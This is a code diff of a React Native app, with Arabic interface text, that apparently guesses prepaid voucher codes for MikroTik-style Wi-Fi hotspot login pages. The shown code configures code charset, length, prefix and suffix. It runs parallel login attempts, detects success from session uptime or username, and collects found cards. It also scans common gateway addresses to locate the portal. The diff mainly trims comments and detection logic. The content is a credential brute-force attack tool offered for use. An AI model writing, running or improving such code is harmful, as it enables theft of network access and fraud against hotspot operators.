@@ -21,7 +21,6 @@ export default function App() {
   const [url, setUrl] = useState('http://192.168.1.1/login');
   const [networkName, setNetworkName] = useState('my_network');
   
-  // إعدادات الشبكة (من الكود البسيط)
   const [networkType, setNetworkType] = useState('1');
   const [charSet, setCharSet] = useState('1');
   const [length, setLength] = useState('4');
@@ -29,7 +28,6 @@ export default function App() {
   const [suffix, setSuffix] = useState('');
   const [allowedDigits, setAllowedDigits] = useState('');
   
-  // إعدادات الباسورد (للنوع 3)
   const [passLength, setPassLength] = useState('4');
   const [passPrefix, setPassPrefix] = useState('');
   const [passSuffix, setPassSuffix] = useState('');
@@ -48,7 +46,6 @@ export default function App() {
   const [progress, setProgress] = useState(0);
   const [showDevTools, setShowDevTools] = useState(false);
   
-  // المتصفح الداخلي
   const [showBrowser, setShowBrowser] = useState(false);
   const [browserUrl, setBrowserUrl] = useState('');
 
@@ -118,7 +115,6 @@ export default function App() {
     } catch { return null; }
   };
 
-  // محرك V14 (بدون كلمة مفتاحية - يعتمد على uptime)
   const checkVoucher = async (voucher, baseUrl) => {
     const { username, password } = voucher;
     const before = await getStatus(baseUrl);
@@ -144,7 +140,6 @@ export default function App() {
       const nowActive = st.logged_in === true || st.logged_in === 'true' || st.logged_in === '1';
       const nowUptime = parseUptime(String(st.uptime || '').trim());
       
-      // إشارات النجاح
       if (u && u === username) return { success: true, status: st };
       if (nowActive && beforeUptime > 30 && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
       if (nowActive && !beforeActive && nowUptime >= 0 && nowUptime <= FRESH_UPTIME_SECONDS) return { success: true, status: st };
@@ -152,22 +147,9 @@ export default function App() {
     return { success: false, status: null };
   };
 
-  // الاكتشاف التلقائي للشبكة (يجرب جميع البوابات الشائعة)
   const handleVerify = async () => {
-    setLogs("⏳ جاري فحص الشبكة والبحث عن t.net...");
-    
-    try {
-      const res = await fetch('http://connectivitycheck.gstatic.com/generate_204');
-      if (res.url && (res.url.includes('/login') || res.url.includes('t.net') || res.url.includes('7.7.7.7'))) {
-        const urlObj = new URL(res.url);
-        const gateway = `${urlObj.protocol}//${urlObj.host}`;
-        setUrl(`${gateway}/login`);
-        setLogs(`✅ تم اكتشاف شبكة الهوت سبوت بنجاح!\nالرابط: ${gateway}/login`);
-        return;
-      }
-    } catch (e) {}
-
-    const targets = ['t.net', '7.7.7.7', '10.0.0.1', '10.5.50.1', '192.168.1.1', '192.168.0.1', '192.168.8.1', '192.168.43.1', '192.168.100.1'];
+    setLogs("⏳ جاري فحص الشبكة تلقائياً...");
+    const targets = ['t.net', '7.7.7.7', '10.0.0.1', '10.5.50.1', '192.168.1.1', '192.168.0.1', '192.168.8.1', '192.168.43.1'];
     
     for (let target of targets) {
       try {
@@ -178,16 +160,9 @@ export default function App() {
           setLogs(`✅ تم اكتشاف شبكة الهوت سبوت بنجاح!\nالرابط: ${testUrl}/login`);
           return;
         }
-        const loginCheck = await fetch(`${testUrl}/login`, { method: 'HEAD' });
-        if (loginCheck.status === 200 || loginCheck.status === 302 || loginCheck.status === 401) {
-          setUrl(`${testUrl}/login`);
-          setLogs(`✅ تم اكتشاف الرابط تلقائياً!\nالرابط: ${testUrl}/login`);
-          return;
-        }
       } catch (e) {}
     }
-    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً.\nتأكد من اتصالك بشبكة المايكروتك، أو أدخله يدوياً (مثال: http://t.net/login)');
-  };
+    setLogs('⚠️ لم يتم اكتشاف الرابط تلقائياً. أدخله يدوياً (مثال: http://t.net/login)');
   };
 
   const openBrowser = () => {
@@ -198,7 +173,7 @@ export default function App() {
   const startEngine = async () => {
     if (isRunning) return;
     setIsRunning(true); setIsPaused(false); setFoundCards([]); stopRef.current = false; pauseRef.current = false;
-    const baseUrl = url.trim().startsWith('http') ? url.trim() : 'http://' + url.trim();
+    const baseUrl = url.trim().startsWith('http') ? url.trim().replace('/login', '') : 'http://' + url.trim().replace('/login', '');
     const count = parseInt(attempts) || 100;
     const par = parseInt(parallel) || 10;
     const delayMs = (parseFloat(waitDelay) || 0.5) * 1000;
@@ -311,7 +286,6 @@ export default function App() {
         </View>
       </ScrollView>
 
-      {/* المتصفح الداخلي */}
       <Modal visible={showBrowser} animationType="slide" onRequestClose={() => setShowBrowser(false)}>
         <SafeAreaView style={{ flex: 1, backgroundColor: '#0B0F19' }}>
           <View style={{ flexDirection: 'row', padding: 10, backgroundColor: '#151C2C' }}>
